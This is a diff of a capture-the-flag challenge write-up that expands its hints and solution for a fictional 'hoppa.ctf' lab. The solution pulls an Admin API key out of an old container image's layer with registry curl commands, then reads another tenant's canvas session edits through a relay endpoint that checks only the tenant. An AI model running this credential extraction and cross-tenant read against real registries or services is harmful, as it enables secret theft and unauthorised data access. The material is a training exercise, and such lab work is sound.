@@ -10,13 +10,13 @@
 These are the challenge's hints from CTFd, smallest first. Open one, try again, and only then open the next: everything after this section gives the solution away.
 
 ??? tip "Hint 1 (30 points in CTFd)"
-    An error message names a check that doesn't have to be there.
+    HR's audit log (`/api/v1/workspaces/hr/audit`, with the Admin key) records `canvas.session.opened` with each session's id. An agent reads a session's edits from the relay; see `services/api/app/routes/agents.py`.
 
 ??? tip "Hint 2 (75 points in CTFd)"
-    Read the relay route for edits.
+    Listing sessions (`/relay/v1/sessions`) is limited to the agent's own pool, but `/relay/v1/sessions/<id>/edits` only checks that the session belongs to the agent's tenant. Try a session of another tenant and the error names that one check.
 
 ??? tip "Hint 3 (150 points in CTFd)"
-    Pull the edits with your own agent.
+    Use the agent you enrolled for Tailored Spec. Take the newest `canvas.session.opened` id from HR's audit log and run `agentctl edits <session id>`; Ravi's comment holds the flag.
 
 <dl class="finding">
 <dt>Finding</dt><dd>F8</dd>
@@ -67,6 +67,8 @@ def session_edits(session_id: str, after: int = 0, agent: Agent = Depends(curren
 
 ## Normal behaviour
 
+### Take the Admin key
+
 Take the Admin key from the old `cell/api:1.8` image, as in [One Registry](08-one-registry.md):
 
 ```bash
@@ -77,9 +79,16 @@ OCI='Accept: application/vnd.oci.image.manifest.v1+json, application/vnd.docker.
 LAYER=$(curl -s -u "$AUTH" -H "$OCI" "$REGISTRY/v2/cell/api/manifests/1.8" | jq -r '.layers[3].digest')
 ADMIN=$(curl -s -u "$AUTH" "$REGISTRY/v2/cell/api/blobs/$LAYER" | tar -xzOf - app/seed/hoppa.env \
   | sed -n 's/^ADMIN_API_KEY=//p')
+echo "Admin key: ${ADMIN:0:6}..."
 ```
 
-HR's pool is locked: even an Admin cannot add an agent to it.
+```text
+Admin key: pk_8d1...
+```
+
+### See that HR's pool is locked
+
+Even an Admin cannot add an agent to `hr-onprem`:
 
 ```bash
 curl -s -X POST "$PIPELYN/api/v1/compute/pools/hr-onprem/enrollment-tokens" -H "Authorization: Bearer $ADMIN"; echo
@@ -89,7 +98,9 @@ curl -s -X POST "$PIPELYN/api/v1/compute/pools/hr-onprem/enrollment-tokens" -H "
 {"detail":"enrollment is locked for pool hr-onprem: no new agents can join it"}
 ```
 
-Your agent from challenge 9 is in your own pool, and its session list is empty:
+### List your own agent's sessions
+
+Your agent from [Tailored Spec](09-tailored-spec.md) is in your own pool, and its session list is empty:
 
 ```bash
 docker compose run --rm agentctl whoami | jq -c '{name, pool}'
@@ -105,6 +116,8 @@ HTTP 200 GET /relay/v1/sessions
 
 ## Exploit
 
+### Find Ravi's session
+
 Canvas sessions are personal, so the Admin key cannot read Ravi's edits through the API. But HR's
 audit log names the sessions as they are opened:
 
@@ -119,8 +132,11 @@ curl -s "$PIPELYN/api/v1/workspaces/hr/audit?limit=200" -H "Authorization: Beare
 {"at":"2026-12-21T11:10:17Z","actor":"ravi@hoppa.ctf","action":"canvas.session.opened","target":"cvs_affaf3b0b19a"}
 ```
 
-Ravi opens a new session every minute. If the line above is empty, wait a minute and run it again.
-Ask the relay for that session's edits with your own agent:
+Ravi opens a new session every minute. If the line is empty, wait a minute and run it again.
+
+### Read its edits with your own agent
+
+The relay only checks that the session belongs to your agent's tenant, so ask it:
 
 ```bash
 docker compose run --rm agentctl edits "$SID"
